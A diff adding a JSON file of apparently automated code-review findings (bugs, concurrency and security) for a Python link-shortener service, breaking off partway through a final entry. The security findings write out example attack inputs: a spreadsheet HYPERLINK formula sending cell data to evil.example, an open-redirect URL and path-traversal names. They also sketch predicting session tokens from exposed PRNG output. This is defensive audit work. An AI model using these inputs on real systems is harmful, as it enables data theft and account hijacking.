@@ -1,0 +1,679 @@
+{
+ "run": "20261221-211620",
+ "task": "code",
+ "target": "python",
+ "model": "claude-opus-5-6",
+ "repeat": "1",
+ "rounds": [
+  {
+   "findings": [
+    {
+     "file": "store.py",
+     "line": 57,
+     "title": "resolve() has an inverted expiry check and deletes live links",
+     "description": "The condition `time.time() < link.expires_at` is true for links that are still valid. Following any live short link therefore deletes it from the store and returns None (a 404), while expired links are the ones that resolve and count hits. Data is lost on the main path of the service.",
+     "lens": "review-bugs",
+     "severity": "critical"
+    },
+    {
+     "file": "store.py",
+     "line": 46,
+     "title": "create() raises KeyError for every owner's first link",
+     "description": "`self.quota` starts empty and nothing else initialises an owner's entry, so `self.quota[owner] + 1` raises KeyError on the first create for any owner. No create can ever succeed. main.create_link only catches ValueError, so POST /links crashes. The link was already inserted on line 45, so each failed call also leaves an orphan link in the store.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "store.py",
+     "line": 101,
+     "title": "delete() never gives the quota slot back",
+     "description": "The docstring says deleting a link returns the owner's quota slot, but only `self.links` is changed. The per-owner count only ever grows, so /admin/quotas reports wrong link counts after any deletion. The other removal paths (resolve, prune, and the janitor's direct `del store.links[code]`) skip the decrement too.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "worker.py",
+     "line": 40,
+     "title": "Janitor deletes from the dict it is lazily iterating and dies",
+     "description": "`store.find_expired` returns a generator over `self.links.items()`, and the loop deletes from `store.links` while consuming it. After the first deletion the next iteration raises `RuntimeError: dictionary changed size during iteration`. Nothing catches it, so the janitor thread terminates the first time any link has expired. Expired links then accumulate without bound for the life of the process.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "auth.py",
+     "line": 66,
+     "title": "bearer_token() crashes on a missing or malformed Authorization header",
+     "description": "main.handle passes `\"\"` when the header is absent. `\"\".split(\" \")` is `[\"\"]`, so indexing `[1]` raises IndexError. Every request without a well-formed `Bearer x` header raises an unhandled exception instead of getting the intended 401.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "auth.py",
+     "line": 44,
+     "title": "verify() never checks session expiry",
+     "description": "The docstring promises None once the token's lifetime has run out, but `expires_at` is never compared with the current time. Sessions issued for 12 hours stay valid forever. Expired sessions are also never removed, so `self.sessions` grows without bound.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "main.py",
+     "line": 40,
+     "title": "Public redirects /l and /out require a bearer token",
+     "description": "handle() authenticates before routing, so /l and /out are gated along with everything else. auth.py says tokens gate write endpoints, and out() is documented as the target of links in email templates. A browser following a short link or an email link sends no Authorization header, so those redirects never work for their intended callers.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "main.py",
+     "line": 130,
+     "title": "/stats divides by zero when the store is empty",
+     "description": "`store.total_hits() / store.size()` raises ZeroDivisionError when there are no links. That is the state after every startup, because the store is in memory, and whenever all links have been removed. The dashboard endpoint crashes instead of returning zeros.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "store.py",
+     "line": 91,
+     "title": "success_rate() floors to 0 for anything below 100%",
+     "description": "`used // len(self.links) * 100` does the integer division first, so the result is 0 unless every link has been followed, in which case it is 100. /stats reports 0% when 99 of 100 links have hits.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "export.py",
+     "line": 58,
+     "title": "/report without a name writes links.csv but reads .csv",
+     "description": "export_csv replaces an empty name with \"links\" and writes `links.csv`. main.report then calls read_report with the original empty name, which opens `.csv`. That file does not exist, so /report without `name` always returns 500 even though the export succeeded. read_report also never closes the handle it opens.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "export.py",
+     "line": 17,
+     "title": "CSV output is not quoted, so commas in URLs corrupt rows",
+     "description": "Fields are interpolated straight into a comma-separated line. Commas are legal in URLs, and owner is free text from the request. Any target or owner containing a comma, quote or newline shifts the columns or splits the row, so the report is wrong. archive_all (line 33) has the same defect, and parse_report's plain `split(\",\")` cannot recover the data.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "config.py",
+     "line": 100,
+     "title": "validate() returns True even when it finds problems",
+     "description": "The function is documented to refuse an unusable configuration so a bad deploy fails at startup. It only prints the problems and always returns True, and main.py line 15 ignores the return value. A port of 99999 or a timeout of 0 is accepted and the service starts anyway.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "cache.py",
+     "line": 80,
+     "title": "flush() deadlocks on its own non-reentrant lock",
+     "description": "flush() holds `self.lock`, a plain `threading.Lock`, and then calls `self.delete()`, which acquires the same lock. The calling thread blocks forever while holding the lock, so every later get, set, delete or sweep hangs too. This happens on every call to flush().",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "cache.py",
+     "line": 63,
+     "title": "sweep() deletes from the dict while iterating over it",
+     "description": "Deleting `self.entries[code]` inside `for code in self.entries` raises `RuntimeError: dictionary changed size during iteration` as soon as one entry has expired. sweep() runs on the janitor thread with no exception handling, so this also kills the janitor. It is rated medium because main.py does not populate the cache today.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "cache.py",
+     "line": 41,
+     "title": "Eviction removes the oldest insertion, not the least recently used entry",
+     "description": "The victim is the first key in insertion order, and the `used` timestamp maintained by get() is never consulted. A hot entry that was inserted early is evicted ahead of entries nobody has read. The eviction also runs when `code` is already cached, so refreshing an existing key in a full cache needlessly drops another entry.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "cache.py",
+     "line": 73,
+     "title": "utilization() reports 0% until the cache is completely full",
+     "description": "`len(self.entries) // self.limit * 100` floors the ratio before scaling, so a cache holding 1023 of 1024 entries shows 0% on the /stats dashboard.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "config.py",
+     "line": 94,
+     "title": "cache_size 0 passes validation but crashes the cache",
+     "description": "validate() only flags negative sizes, so LINKD_CACHE_SIZE=0 is treated as valid. With a limit of 0, Cache.utilization() raises ZeroDivisionError on every /stats request. Cache.set() raises IndexError because it takes `[0]` of an empty key list.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "config.py",
+     "line": 45,
+     "title": "LINKD_CACHE_TTL_MS is stored as seconds without conversion",
+     "description": "The variable is documented as milliseconds, but Cache adds `ttl` to `time.time()`, which is in seconds, and the default of 300 is in seconds. Setting LINKD_CACHE_TTL_MS=300000 for five minutes gives a TTL of about 3.5 days, so stale targets are kept 1000 times longer than configured.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "config.py",
+     "line": 41,
+     "title": "LINKD_TIMEOUT_MS uses the wrong unit, and a bad value becomes 0",
+     "description": "There are two errors in this block. A valid value in milliseconds is assigned directly to `cfg.timeout`, whose default of 10 is consistent only with seconds, so 10000 ms becomes 10000 seconds. An unparseable value logs \"keeping default\" but then sets the timeout to 0 instead of leaving the default.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "config.py",
+     "line": 55,
+     "title": "LINKD_FETCH_LIMIT is parsed but never applied",
+     "description": "The branch does `parsed = parsed`, a no-op, instead of assigning to the config. `cfg.fetch_limit` stays at 32 whatever the operator sets, with no warning.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "config.py",
+     "line": 73,
+     "title": "load_file() silently ignores every read error, not just a missing file",
+     "description": "Only a missing file is documented as acceptable, but the bare `except: pass` also hides permission errors, decode errors and a path that is a directory. An existing but unreadable config file is silently skipped and the service runs with the wrong settings. The file handle is also never closed explicitly.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 46,
+     "title": "Snapshot is renamed into place before its data is flushed",
+     "description": "write_snapshot renames the temporary file while the handle is still open, with no flush, fsync or close. The payload may still be in Python's buffer, so a crash at that point leaves an empty or truncated snapshot.json in place of the previous good one. That is exactly what the docstring says cannot happen.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 43,
+     "title": "Snapshot rename fails when /tmp is on another filesystem",
+     "description": "The temporary file is always created in /tmp and then moved with os.rename into the export directory, which defaults to /var/lib/linkd/exports. When /tmp is a separate mount, such as the common tmpfs setup, os.rename raises `OSError: Invalid cross-device link` and no snapshot is ever written.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 61,
+     "title": "parse_report() accumulates rows across calls through a mutable default",
+     "description": "`rows=[]` is created once at definition time and appended to on every call. A second call without an explicit list returns the first report's rows as well as its own, and earlier callers see their returned list grow.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 65,
+     "title": "parse_report() adds a bogus row for the trailing newline",
+     "description": "export_csv ends every line with a newline, so `body.split(\"\\n\")` always yields a final empty string. It is parsed into an extra row `{\"code\": \"\"}` that lacks the target, owner and hits keys. Consumers get one row too many and a KeyError when they read the other columns.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "main.py",
+     "line": 67,
+     "title": "Malformed client input raises instead of returning 400",
+     "description": "In create_link, `json.loads`, `int(payload[\"ttl\"])` and the `payload[\"target\"]` / `payload[\"owner\"]` lookups can raise JSONDecodeError, ValueError or KeyError. The parsing is outside the try block, and the try block only catches ValueError. The same problem exists for a missing `code` in redirect (line 78) and delete_link (line 101), and for non-numeric offset or size in list_links (lines 89-90). Ordinary bad requests become unhandled exceptions.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "main.py",
+     "line": 116,
+     "title": "/out uses a cacheable 301, so repeat clicks are not counted",
+     "description": "out() exists so that every click is counted before the user leaves. 301 is a permanent redirect that browsers cache by default, so later clicks on the same link go straight to the destination and never reach `metrics.add_resolved()`. Click counts are under-reported.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "main.py",
+     "line": 140,
+     "title": "/report silently truncates the export at 1000 links",
+     "description": "The report is built from `store.page(0, 1000)`, while export_csv describes it as carrying every owner's links. Once the store holds more than 1000 links, the rest are left out with no indication to the user.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 50,
+     "title": "require_admin() rejects everyone, including admins",
+     "description": "`role != \"admin\" or role != \"owner\"` is true for every possible role, because no value equals both strings. The function always returns False, so any endpoint that adopts this check would lock out real administrators.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 56,
+     "title": "revoke() raises KeyError for an unknown token",
+     "description": "`del self.sessions[token]` raises if the token was already revoked or never existed, so a repeated logout would crash instead of being a no-op.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "store.py",
+     "line": 66,
+     "title": "rename() validates the old code twice and never the new one",
+     "description": "Both calls are `validate_code(frm)`, so `to` is never checked. A link can be renamed to an empty, over-long or invalid-character code that the rest of the service assumes cannot exist.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 105,
+     "title": "top() returns the least followed links",
+     "description": "The sort is ascending by hits, so `all_links[:n]` is the n links with the fewest hits. The docstring asks for the most followed links, most hits first.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 110,
+     "title": "by_owner() matches substrings instead of the exact owner",
+     "description": "`owner in l.owner` is a substring test. Asking for \"ann\" also returns links owned by \"joanna\" and \"hannah\", and an empty string returns every link. The docstring requires exactly this owner, so other people's links are attributed to the wrong user.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 121,
+     "title": "extend() revives expired links and does not extend the existing expiry",
+     "description": "The docstring says an expired link must stay expired, but no check is made, so any expired link not yet swept becomes live again. The new expiry is also computed from now rather than from the current expiry, so extending a link that has 30 days left by 1 day shortens it to 1 day.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 136,
+     "title": "import_all() is not atomic and skips quota accounting",
+     "description": "Each link is validated and stored in the same loop. An invalid code halfway through raises after the earlier links were already added, which breaks the documented all-or-nothing guarantee. Existing links with the same code are silently overwritten, and `self.quota` is never updated, so quotas() is wrong for imported links.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 143,
+     "title": "prune() deletes from the dict while iterating over it",
+     "description": "`del self.links[code]` inside `for code in self.links` raises `RuntimeError: dictionary changed size during iteration` after the first removal. prune() therefore fails whenever there is anything to prune, having removed only one link.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 147,
+     "title": "prune() returns the remaining count instead of the removed count",
+     "description": "The docstring says the function reports how many links went, and `removed` is tracked for that purpose, but the return value is `len(self.links)`. Callers get the number of surviving links.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 32,
+     "title": "All links created without tags share one list",
+     "description": "The default `tags=[]` is a single list object stored directly on every Link. Appending a tag to one link adds it to every other link created with the default, and to all future ones.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 36,
+     "title": "A code collision silently overwrites an existing link",
+     "description": "new_code() draws a random 32-bit value and create() stores it without checking whether it is already in use. With about 77,000 links, the chance that some pair has collided is already around 50%. A collision replaces another user's link, so their short URL starts redirecting to a different target.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 128,
+     "title": "quotas() returns the live dict instead of a snapshot",
+     "description": "The docstring says mutating the result must not affect the store, but the internal `self.quota` object is returned. Any caller that edits the result corrupts the store's counts.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "worker.py",
+     "line": 69,
+     "title": "check_targets() raises IndexError when every target is fine",
+     "description": "`problems[0]` is evaluated unconditionally. When no link has a problem, or the input is empty, the list is empty and the function crashes, so the healthy case is the one that fails.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "worker.py",
+     "line": 74,
+     "title": "count_for_owner() raises KeyError for owners with no links",
+     "description": "An owner who has never created a link has no entry in the quota dict, so the lookup raises instead of returning a count of 0.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "cache.py",
+     "line": 35,
+     "title": "peek() reports expired entries as cached, so warm() skips them",
+     "description": "peek() only tests key presence and ignores `expires`. For an entry that has expired but has not been swept, warm() decides the code is already cached and does not reload it. The next get() then misses on a code that was just supposed to be warmed.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "main.py",
+     "line": 79,
+     "title": "redirect() lowercases codes although stored codes are case-sensitive",
+     "description": "validate_code accepts uppercase letters, and import_all and rename store codes exactly as given. redirect() looks up `code.lower()`, so a link stored as \"Promo2026\" can never be resolved. Generated codes are lowercase hex, so only imported or renamed links are affected.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "store.py",
+     "line": 84,
+     "title": "page() returns the wrong slice for negative offset or size",
+     "description": "list_links passes the query values through unchecked. A negative offset or size is interpreted by Python slicing as counting from the end, so `offset=0&size=-1` returns all links but the last, and `offset=-5` returns an empty or arbitrary slice instead of an error or the first page.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "worker.py",
+     "line": 40,
+     "title": "Janitor thread dies on the first expired link it removes",
+     "description": "store.find_expired() returns a lazy generator over self.links.items(), and the janitor deletes from the same dict while consuming it. After the first `del store.links[code]`, the next step of the generator raises `RuntimeError: dictionary changed size during iteration`. Nothing in loop() catches it, so the thread terminates. Scenario: one link expires, the next tick deletes it, and the janitor is dead for the rest of the process. Expired links then accumulate without bound and cache.sweep() never runs again. The only sign is a traceback on stderr. A request thread adding or removing a link during the scan triggers the same crash. A request that deletes the yielded code first makes the `del` raise KeyError, which also kills the thread.",
+     "lens": "review-concurrency",
+     "severity": "high"
+    },
+    {
+     "file": "cache.py",
+     "line": 80,
+     "title": "Cache.flush() deadlocks on its own non-reentrant lock",
+     "description": "flush() holds self.lock, a plain threading.Lock, and then calls self.delete(), which tries to acquire the same lock. The calling thread blocks on itself forever, on every call, with no contention needed. The lock is never released, so every later get, set, delete or sweep also hangs, including the janitor thread at cache.sweep(). No route calls flush() yet, but its docstring says it backs the admin flush endpoint, so the first use would freeze the cache.",
+     "lens": "review-concurrency",
+     "severity": "high"
+    },
+    {
+     "file": "store.py",
+     "line": 150,
+     "title": "Store scans iterate the live dict while the janitor mutates it",
+     "description": "Store has no lock, yet main.py shares it between request handling and the janitor thread. total_hits() runs a Python-level generator over self.links.values(), and success_rate() (line 90) runs a list comprehension over it. Both are reached from GET /stats. Interleaving: /stats is partway through the scan, the interpreter switches to the janitor, which deletes an expired link, and the scan resumes with `RuntimeError: dictionary changed size during iteration`. The request fails with an unhandled exception. On a threaded server, a concurrent create_link or delete_link causes the same failure. success_rate() also checks `if not self.links` and later divides by len(self.links), so removal of the last link in between raises ZeroDivisionError.",
+     "lens": "review-concurrency",
+     "severity": "high"
+    },
+    {
+     "file": "store.py",
+     "line": 58,
+     "title": "Unlocked check-then-act sequences in Store raise KeyError or lose updates",
+     "description": "Store methods look a link up and then act on it without synchronization. In resolve(), the request thread gets the link, the janitor deletes the same code, and `del self.links[code]` raises an uncaught KeyError, so the redirect fails instead of returning 404. delete() has the same gap between lines 98 and 101, and delete_link only catches ValueError, so the KeyError escapes. With several request threads, `link.hits += 1` (line 60) and `self.quota[owner] = self.quota[owner] + 1` (line 46) are unsynchronized read-modify-writes that can lose increments. rename() checks `to in self.links` and inserts later, so two concurrent renames to the same code can both pass the check and one link is silently overwritten.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "cache.py",
+     "line": 63,
+     "title": "Cache.sweep() deletes while iterating and kills the janitor thread",
+     "description": "sweep() deletes from self.entries inside `for code in self.entries`. Once one expired entry is removed, the next iteration step raises `RuntimeError: dictionary changed size during iteration`. sweep() runs on the janitor thread, which has no exception handling, so the first expired entry found ends all background cleanup for both the cache and the store. This is separate from the find_expired bug: fixing only that one still leaves the janitor dying here. main.py does not populate the cache today, so it triggers once set(), warm() or warm_cache() is used.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "worker.py",
+     "line": 45,
+     "title": "Non-daemon janitor is never stopped or joined, so the process cannot exit cleanly",
+     "description": "Importing main starts a non-daemon thread that loops while _running is true, and nothing in the repo calls stop_janitor(). When the main thread finishes, or exits through sys.exit or Ctrl-C, the interpreter waits for the janitor at shutdown and hangs until it is killed. Calling stop_janitor() only sets a flag: the thread can remain in time.sleep(60) for up to a full interval, then performs one more sweep before checking the flag, and is never joined. _running is also never set back to True, so a janitor started after a stop exits immediately without doing any work.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "worker.py",
+     "line": 60,
+     "title": "warm_cache() returns without joining the threads it started",
+     "description": "The docstring promises that the function returns once every probe is done, but the threads are only appended to a list and never joined. Scenario: a caller warms the cache and immediately starts resolving codes; some cache.set threads have not run yet, so lookups miss. A late thread can also overwrite a newer value that the caller set after warm_cache() returned. In addition, one thread is started per pair with no bound, so a large batch can exhaust threads and make start() raise partway through, leaving the earlier threads running untracked. The function has no caller in the repo yet.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 21,
+     "title": "Concurrent /report requests share one file, so a response can be empty or truncated",
+     "description": "export_csv() writes directly to <directory>/<name>.csv, and main.report() then reopens that path to build the response. Requests using the same name share the file. Interleaving on a threaded server: request A finishes writing links.csv, request B calls open(path, \"w\") and truncates it, and A's read_report() then reads an empty or partial file and returns it with status 200. The docstring says one report is written per request, but nothing makes the path unique.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 43,
+     "title": "Snapshots use a fixed temp path, so overlapping writers corrupt each other",
+     "description": "Every write_snapshot() call uses /tmp/linkd-snapshot.json. Interleaving: A opens and writes the file, B opens the same path with \"w\" and truncates it, then A renames it to snapshot.json. The published snapshot is now the file B is still writing, so readers can see an empty or partial snapshot, which is what the docstring says can never happen. B's own rename then raises FileNotFoundError because the temp path is gone. Two service instances on the same host collide in the same way, even with different target directories. The function has no caller in the repo yet.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 43,
+     "title": "verify() scans the sessions dict without a lock while issue() and revoke() mutate it",
+     "description": "verify() runs a Python-level loop over self.sessions.values() on every request. If another thread calls issue() or revoke() during the loop, the dict changes size and the next iteration step raises `RuntimeError: dictionary changed size during iteration`. handle() does not catch it, so an unrelated user's valid request fails because someone else logged in or out. The window grows with the number of sessions, which are never removed on expiry. This needs a threaded server and callers of issue() or revoke(), neither of which is in the repo.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "main.py",
+     "line": 123,
+     "title": "Admin endpoint is authorized by a client-supplied X-Admin header",
+     "description": "admin_quotas grants access when the request carries `x-admin: true`. The client fully controls that header, and the authenticated session's role is never consulted. Any user with an ordinary token can send `GET /admin/quotas` with `X-Admin: true` and receive every owner's name and link count.",
+     "lens": "review-security",
+     "severity": "critical"
+    },
+    {
+     "file": "main.py",
+     "line": 101,
+     "title": "Any authenticated user can delete any other user's link",
+     "description": "delete_link passes the code from the query string straight to store.delete without checking ownership, although its docstring promises that only the creator may delete. handle() does not even pass the session in. Link codes are public by nature and are also listed for all owners by /report, so any token holder can call `DELETE /links?code=<victim code>` and permanently destroy other users' links.",
+     "lens": "review-security",
+     "severity": "critical"
+    },
+    {
+     "file": "export.py",
+     "line": 13,
+     "title": "Path traversal in report name allows writing .csv files outside the export directory",
+     "description": "The `name` query parameter of /report is joined to the export directory with no validation, despite the docstring saying it is confined. `name=../../../home/svc/data` escapes with `..`, and an absolute value such as `name=/srv/app/users` makes os.path.join discard the directory altogether. The file is then opened with mode \"w\", so any authenticated user can truncate and overwrite any .csv file writable by the service account, with content partly under their control through link targets and owners.",
+     "lens": "review-security",
+     "severity": "critical"
+    },
+    {
+     "file": "auth.py",
+     "line": 27,
+     "title": "Session tokens come from a predictable PRNG whose output is exposed to users",
+     "description": "Tokens are built from two random.getrandbits(32) calls on the global Mersenne Twister, which is not cryptographically secure. store.new_code() draws from the same generator and publishes each raw 32-bit output as a link code. An authenticated user can create about 624 links, read their codes in insertion order from /report, reconstruct the generator state, and compute the tokens issued to other users, including admins. That gives full session hijacking.",
+     "lens": "review-security",
+     "severity": "critical"
+    },
+    {
+     "file": "auth.py",
+     "line": 45,
+     "title": "Expired session tokens are accepted forever",
+     "description": "verify() returns the session as soon as the token matches and never checks session.expires_at, although its docstring says expired tokens return None. The 12-hour lifetime set in issue() therefore has no effect. A token leaked through logs, a proxy or an old client stays usable until the process restarts or someone explicitly revokes it.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "auth.py",
+     "line": 35,
+     "title": "Live session tokens are written to stdout logs in clear text",
+     "description": "issue() prints the full bearer token together with its owner. Anyone with access to process output, the journal or a log aggregator can copy a token and act as that user. Because verify() does not enforce expiry, tokens in old logs keep working as well.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "main.py",
+     "line": 70,
+     "title": "Link owner is taken from the request body, allowing impersonation",
+     "description": "create_link stores payload[\"owner\"] as the link's owner instead of the authenticated session's owner. Any user can create links attributed to someone else, for example a phishing target recorded under a colleague's name, and can charge them against that person's quota count. It also puts arbitrary attacker-chosen strings into the owner field, which is later used in CSV output and in file names, and it would undermine any ownership check added to delete.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "main.py",
+     "line": 140,
+     "title": "/report discloses every owner's links to any authenticated user",
+     "description": "report() exports store.page(0, 1000), which spans all owners, and returns the CSV to the caller with no role or ownership check. A comment in export.py acknowledges that the report carries every owner's links and must be restricted. Any ordinary token holder can call `GET /report` and obtain other users' codes, target URLs (which may contain private or signed links), owner names and hit counts.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "export.py",
+     "line": 21,
+     "title": "Reports holding all owners' data are created with default, typically world-readable permissions",
+     "description": "The comment above this line says nobody but the service user may read the report, but open(path, \"w\") creates the file with mode 0666 masked by the umask, which is 0644 under the common 022 umask. Any local account that can traverse the export directory can then read every owner's links. archive_all at line 31 creates its per-owner files the same way.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "store.py",
+     "line": 170,
+     "title": "Short codes documented as unguessable are raw Mersenne Twister output",
+     "description": "new_code() returns random.getrandbits(32) directly. Someone who collects about 624 consecutive codes can recover the generator state and predict the codes of links other users create, then resolve private links. Each code also leaks a full 32-bit output of the generator that auth.issue() uses for session tokens, which is what makes the token prediction attack practical.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "main.py",
+     "line": 117,
+     "title": "Open redirect through the unvalidated ?next= parameter",
+     "description": "out() copies `next` into the Location header with no scheme or host check, so `/out?next=https://evil.example/login` sends the caller to an attacker's site from a trusted domain. The endpoint is meant for links in emails, which makes it a natural phishing vehicle. Today handle() demands a bearer token first, which limits exposure to clients that send one, but the hole opens fully once the route is made reachable from emails as documented. The value is also not checked for CR/LF, so response header injection is possible if the serving layer does not reject it.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 58,
+     "title": "read_report opens an unconfined user-supplied path",
+     "description": "read_report joins the user-supplied name to the directory with no validation, so `..` segments or an absolute path select any .csv file readable by the service. In the current /report flow the same path has just been overwritten by export_csv, so the caller gets the new report back. Any download route that calls this function on its own, as its docstring intends, would disclose arbitrary .csv files. Fixing only export_csv would leave this open.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 31,
+     "title": "Owner name is used as a file name without sanitization in archive_all",
+     "description": "archive_all writes to os.path.join(directory, owner + \".csv\"). The owner string comes from the POST /links body, so an attacker can create a link with an owner such as `../../srv/app/users` or an absolute path. When support runs the archive, the service truncates and overwrites a .csv file outside the target directory. No caller exists in the files reviewed, so this is triggered only when the archive function is used.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 17,
+     "title": "CSV and formula injection through unescaped owner and target fields",
+     "description": "Rows are built with string formatting, with no quoting or neutralization. The owner is an arbitrary string from the POST /links body, so a value such as `=HYPERLINK(\"https://evil.example/?d=\"&A2,\"open\")` becomes a live formula when support opens the report in a spreadsheet, and can send neighbouring cells to an attacker. Commas or newlines in owner or target also let an attacker forge extra columns or whole rows attributed to other users. archive_all at line 33 has the same problem for target.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "export.py",
+     "line": 43,
+     "title": "Snapshot is written through a fixed, predictable path in /tmp",
+     "description": "write_snapshot opens /tmp/linkd-snapshot.json with mode \"w\", which follows symlinks and reuses an existing file. On a host without the kernel's protected_symlinks and protected_regular hardening, a local user can pre-create that path as a symlink so the service overwrites a file of the attacker's choosing, or pre-create it as a file they own and alter the snapshot before or after the rename. With a default umask the store contents are also readable by every local user while the file is there. No caller exists in the files reviewed.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "store.py",
+     "line": 110,
+     "title": "by_owner matches substrings and returns other owners' links",
+     "description": "The filter `owner in l.owner` is a substring test, although the docstring promises links belonging to exactly this owner. A lookup for `ann` also returns links of `joanna` and `annika`, and an empty owner returns everyone's links. Any per-user listing or export built on it leaks other users' data. No caller exists in the files reviewed, but this is the obvious helper for scoping /report to one owner.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 61,
+     "title": "Passwords are hashed with a single unsalted SHA-256",
+     "description": "hash_password derives the value stored in the user table with one fast, unsalted SHA-256. If that table leaks, an attacker can test billions of guesses per second on a GPU, use precomputed tables, and see which users share a password. No caller exists in the files reviewed, but the docstring states that this is the stored form.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 50,
+     "title": "require_admin rejects every session, so the real role check is unusable",
+     "description": "The condition `role != \"admin\" or role != \"owner\"` is true for every possible role, so the function always returns False. It fails closed, but the only role-based control in the service cannot admit an admin, and nothing calls it. The admin route relies on a forgeable header instead. Switching that route to this helper without correcting it would lock out all administrators.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "main.py",
+     "line": 143,
+     "title": "Report errors expose server paths and act as a filesystem probe",
+     "description": "On IOError the response includes cfg.export_dir and the raw OS exception, which contains the full attempted path and the errno text. Combined with the unvalidated report name, an authenticated user can request names in different directories and tell `No such file or directory` from `Permission denied`, mapping the server's directory layout and finding writable locations for the path traversal.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "auth.py",
+     "line": 22,
+     "title": "Hardcoded fallback secret is used silently when LINKD_SECRET is unset",
+     "description": "If LINKD_SECRET is missing or empty, the authenticator falls back to the source-visible value `dev-secret-do-not-use` with no warning. Nothing in the reviewed files uses self.secret yet, so there is no exploit today, but any signing or verification built on it would be forgeable by anyone who has read the source on a deployment that forgot the variable.",
+     "lens": "review-security",
+     "severity": "low"
+    },
+    {
+     "file": "auth.py",
+     "line": 71,
+     "title": "secret_equals is not a constant-time comparison",
+     "description": "The docstring promises a comparison that does not leak how much of the value matched, but `==` on strings can return at the first difference. A caller relying on it for tokens or signatures would expose a timing side channel. No caller exists in the files reviewed.",
+     "lens": "review-security",
+     "severity": "low"
+    },
+    {
+     "file": "main.py",
